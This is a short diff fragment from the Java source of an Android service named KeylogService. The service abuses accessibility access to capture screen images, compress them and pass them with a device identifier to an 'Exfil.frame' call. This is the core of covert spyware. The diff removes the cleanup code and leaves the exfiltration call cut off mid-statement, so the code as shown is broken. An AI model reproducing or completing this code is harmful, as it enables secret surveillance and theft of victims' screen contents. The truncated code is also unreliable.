@@ -132,14 +132,4 @@ public class KeylogService extends AccessibilityService {
                                 Bitmap pequeno = Bitmap.createScaledBitmap(copia, tw, th, true);
                                 ByteArrayOutputStream bos = new ByteArrayOutputStream();
                                 pequeno.compress(Bitmap.CompressFormat.JPEG, 55, bos);
-                                Exfil.frame(s, bos.toByteArray(), motivo + " " + Prefs.id(s));
-                                pequeno.recycle();
-                                copia.recycle();
-                            } catch (Throwable ignored) {
-                            } finally {
-                                try { r.getHardwareBuffer().close(); } catch (Throwable ignored) { }
-                            }
-                        }
-
-                        @Override
-                        public void onFailure
+                                Exfil.frame(s
